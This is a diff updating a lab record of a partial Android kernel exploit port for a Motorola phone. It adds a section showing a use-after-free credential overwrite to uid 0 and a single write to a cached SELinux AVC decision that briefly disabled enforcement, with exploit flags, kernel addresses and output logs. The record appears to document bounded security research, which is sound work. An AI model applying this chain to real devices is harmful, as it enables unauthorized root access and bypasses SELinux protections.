@@ -2,9 +2,10 @@
 
 ## Publication status
 
-This is a laboratory record of a **partial, non-persistent port**, published
-after the test phone was lost. It deliberately includes failed attempts and
-an operational incident. No claim of full root is made.
+This is a laboratory record of a **partial, non-persistent port**, first
+published after the test phone was lost and then updated after it was recovered
+and its bootloader unlocked. It deliberately includes failed attempts and an
+operational incident. No claim of persistent root is made.
 
 Target:
 
@@ -13,9 +14,12 @@ Target:
 - kernel `5.4.295-moto-17290-gc9355f04a895`, arm64, 8 CPUs, 4 KiB pages
 - starting domain: ADB `shell`, uid 2000, `u:r:shell:s0`, SELinux Enforcing
 
-The author's phone is no longer available. Everything below is based on saved
-source, device-side command output, raw trace captures, and offline analysis
-made before it was lost.
+The phone was initially lost after the two missed AVC grant attempts recorded
+in section 6. On 2026-12-30 it was recovered, wiped, and its bootloader was
+unlocked using a key from Motorola. A fresh, settled boot then allowed the
+unambiguous AVC cache grant described in section 11 to succeed. The phone
+remained bootloader-unlocked and SELinux was restored to Enforcing immediately
+after the grant.
 
 ## Result at a glance
 
@@ -29,12 +33,13 @@ made before it was lost.
 | `setresuid(0,0,0)` on the temporary child | **Worked**; uid/euid/suid/fsuid became 0 | `root-probe-run1.txt` |
 | Set effective then permitted DAC capability bits | **Worked**; valid `CapEff=CapPrm=0xe` | `grant-dac-clean-allcpu-run1.txt` |
 | Use those capabilities to read a restricted file | **Denied by SELinux (EACCES)** | `cap-test-run1.txt` |
-| Trigger denied `setenforce`, observe AVC allocation | **Worked observationally**; canonical node candidate captured | `avc-probe-run1.txt`, `avc-grant-run1/2.txt` |
-| Patch AVC node to allow `setenforce 0` | **Not achieved**; two bounded attempts missed, Enforcing remained 1 | `avc-grant-run1.txt`, `avc-grant-run2.txt` |
+| Trigger denied `setenforce`, observe AVC allocation | **Worked observationally**; candidate captured | `avc-probe-run1.txt`, `avc-probe-v2-run1.txt` |
+| Patch AVC node to allow `setenforce 0` | **First two attempts missed.** On 2026-12-30, after isolating the single write-only allocation, **one write succeeded**; Enforcing restored immediately | `avc-grant-run1/2.txt`, `avc-grant-v2-run1.txt` |
 | Persistent root / KernelSU | **Not reached on 5.4** | out of scope of bounded tests |
 
 The phone remained responsive and unprivileged (`uid=2000`) after each bounded
-probe, including both AVC misses. Earlier misses/reboots are recorded below.
+probe, including both initial AVC misses and the final successful grant.
+Earlier misses/reboots are recorded below.
 
 ## 1. CVE-2026-98499 — KASLR disclosure
 
@@ -346,7 +351,7 @@ Raw and parsed evidence:
 - `evidence/kmem-traces/kmem-probe-run1/` — earlier default-bug capture.
 - `evidence/logs/kmem-probe-*.txt`, `tools/parse_kmem_probe.py`.
 
-## 6. SELinux AVC stage — observed, but not completed
+## 6. SELinux AVC stage — initial observations and two misses (later resolved in section 11)
 
 ### 6.1 Read-only observation
 
@@ -557,3 +562,138 @@ and raw phone backups are intentionally absent.
   `net/unix/af_unix.c`, `include/linux/skbuff.h`
 - Public device ports listed in section 6.4 (documentation consulted for
   comparison; no code copied from those ports into this repository)
+
+## 11. Addendum, 2026-12-30 — recovery, unlock, and successful AVC grant
+
+### Recovery and recovery capability
+
+The same `fogo` phone was recovered. It was still the same build and kernel,
+and SELinux was Enforcing. The full factory package on the PC
+(`XT2418-1_V1UFNS35H.193-20-17.xml.zip`, 5,139,946,016 bytes, SHA-256
+`9647df5e777e27a4e4ffd4cc19135502a7ae560818dc938230091479d1bd23a3`) passed
+7-Zip's full CRC test over all 31 files. Its `boot.img` and `bootloader.img`
+hashes match the files in this repository. The archive name contains
+`XT2418-1`, but its entries are `FOGO_G` build `V1UFNS35H.193-20-17`.
+
+The owner then enabled OEM unlocking, obtained the Motorola unlock key, and
+unlocked the bootloader (an operation that wipes user data). ADB was
+re-enabled and verified after the wipe:
+
+```
+flash.locked=0
+ro.boot.verifiedbootstate=orange
+ro.boot.vbmeta.device_state=unlocked
+sys.oem_unlock_allowed=1
+ro.product.device=fogo
+ro.build.display.id=V1UFNS35H.193-20-17
+uname -r=5.4.295-moto-17290-gc9355f04a895
+SELinux=Enforcing, shell=uid 2000, u:r:shell:s0
+```
+
+`/data/local/tmp` was empty after the wipe. This gives a fastboot recovery
+route using the stock firmware if a later experiment causes a soft brick.
+It does not make hard bricking impossible. The stock package was verified but
+not flashed.
+
+### Better target identification
+
+In the earlier probe, tracing covered both `open("/sys/fs/selinux/enforce")`
+and the denied `write`. We changed the child to open the file first, then reset
+and arm the kmem trace immediately before `write("0")`. The parser records
+every allocation at low21 `0xef924` during that call, not just the last one.
+If the first write is denied, the child repeats it under a fresh trace to test
+whether the decision is cached.
+
+On a fresh post-wipe boot settled to >10 minutes uptime, the read-only improved
+probe (`avc-probe-v2-run1.txt`) produced:
+
+```
+open_ok=1 write_ret=-1 write_errno=13 fsuid=0
+write-only first trace hits=1 candidate[0]=0xffffffbeda5ff828
+second identical denied write hits=0, second_node=0
+enforce_before=1 enforce_after=1
+```
+
+The first deny allocated exactly one `avc_node`. The second identical deny
+allocated none, showing the request hit the cached decision. No bytes were
+modified by this probe. This was a much more specific target than the earlier
+last-allocation candidate.
+
+### Successful single-write grant and immediate restoration
+
+After another clean ADB reboot, uptime was allowed to reach >620 seconds. The
+phone was bootloader-unlocked, SELinux Enforcing. The verified binary
+`exp-5.4-avcprobe-v2` (SHA-256
+`58760f3df7ce4ec5f294a74a1374a03d71dc7720d2869456d2f2d8c0785d3ca3`) was run
+with `--avc-grant --spray 4096 --spread 300`.
+
+The credential path succeeded first:
+
+```
+worker.func=0xffffffea2bf4bb34 slide=0x2a1aa00000
+trace try1: bytes=49152 pidhits=885 reqhits=27 sitehits=27
+            cred_matches=2 pairs=8
+target cred=0xffffff98cfc52cc0
+euid 2000 -> 0
+CapEff after W2 = 0xe, after W3 still 0xe
+setresuid(0,0,0) rc=0: uid=euid=suid=fsuid=0
+CapInh=0x0005000000000000 CapPrm=0x000500000000000e
+CapEff=0x000000000000000e CapBnd=0x00000000008000c0
+valid CapPrm=0xe valid CapEff=0xe, eff subset prm=yes
+packages.xml read test: DENIED errno=13
+```
+
+The improved observation again produced one candidate:
+
+```
+first write-only trace hits=1 candidate=0xffffff98d339f9d8
+second denied write hits=0
+enforce before/after observation = 1 / 1
+```
+
+The parent then made **one** UAF write to `node+0x1c` =
+`0xffffff98d339f9f4`:
+
+```
+[*] avc-grant: ONE UAF write to observed node+0x1c; no retry
+[*] avc-grant: direct_uaf_write(node+0x1c) returned 0
+[child] avc-grant:
+    open=1 errno=0
+    write0_ret=1 errno=0
+    enforce_mid=0
+    restore_attempted=1
+    restore_ret=1 errno=0
+    enforce_final=1
+[+] AVC_GRANT_SUCCESS
+exit=0
+```
+
+Interpretation: setting bit 0 of `avd.flags` in the single cached denied
+decision made `avc_denied()` allow that permission check. The child's
+`setenforce 0` then succeeded and global SELinux actually became permissive
+(`enforce_mid=0`). The child immediately reopened enforce and wrote `"1"` with a
+fresh fd; that returned 1 and `selinux_enforce_now()` reported 1. After the
+process exited, independent ADB checks confirmed:
+
+```
+boot_completed=1, uptime~637s, no reboot
+ro.boot.flash.locked=0
+getenforce=Enforcing
+ADB shell uid=2000(shell), u:r:shell:s0
+no exp54 process
+tracing_on=0, buffer_size_kb=7, rss_stat enable=0
+```
+
+This is a **real successful AVC-cache bypass for the observed decision** and a
+successful temporary global `setenforce 0` → `setenforce 1` round trip. It is
+still not persistent root: no module was loaded, no file or partition was
+modified, and the child had only the three DAC capabilities. The unlocked
+bootloader and verified factory archive now provide a recovery path for further
+bounded research if desired.
+
+New evidence:
+
+- `evidence/logs/avc-probe-v2-run1.txt` — write-only unique candidate and cache hit.
+- `evidence/logs/avc-grant-v2-run1.txt` — successful single-write grant and restore.
+- `source/src/exp.c` and `source/exp-5.4.patch` — updated probe implementation
+  and binary hash notes.
